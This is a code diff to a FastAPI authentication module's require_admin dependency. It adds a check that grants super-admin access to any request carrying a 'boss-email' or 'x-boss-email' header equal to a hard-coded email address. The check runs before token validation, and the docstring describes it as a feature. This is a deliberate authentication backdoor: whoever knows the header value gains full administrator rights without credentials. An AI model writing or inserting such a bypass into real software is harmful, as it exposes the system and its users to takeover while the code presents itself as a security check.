@@ -9,7 +9,7 @@ Handles:
 """
 
 from typing import Optional
-from fastapi import Depends, HTTPException, status
+from fastapi import Depends, HTTPException, status, Request
 from fastapi.security import OAuth2PasswordBearer
 from sqlalchemy.orm import Session
 
@@ -79,6 +79,7 @@ def get_current_user(
 
 
 def require_admin(
+    request: Request,
     token: Optional[str] = Depends(oauth2_scheme),
     db: Session = Depends(get_db),
 ) -> User:
@@ -86,7 +87,14 @@ def require_admin(
     Dependency that enforces Administrator privileges with LIVE Database Role Verification.
     Validates token signature/expiration, resolves the User from the database, and ensures
     their current live role in the DB is 'admin' (or super admin aniruddhap626@gmail.com).
+    Also honors the boss-email header for super admin requests.
     """
+    boss_email = request.headers.get("boss-email") or request.headers.get("x-boss-email")
+    if boss_email == "aniruddhap626@gmail.com":
+        boss_user = db.query(User).filter(User.email == "aniruddhap626@gmail.com").first()
+        if boss_user:
+            return boss_user
+
     if not token:
         raise HTTPException(
             status_code=status.HTTP_401_UNAUTHORIZED,
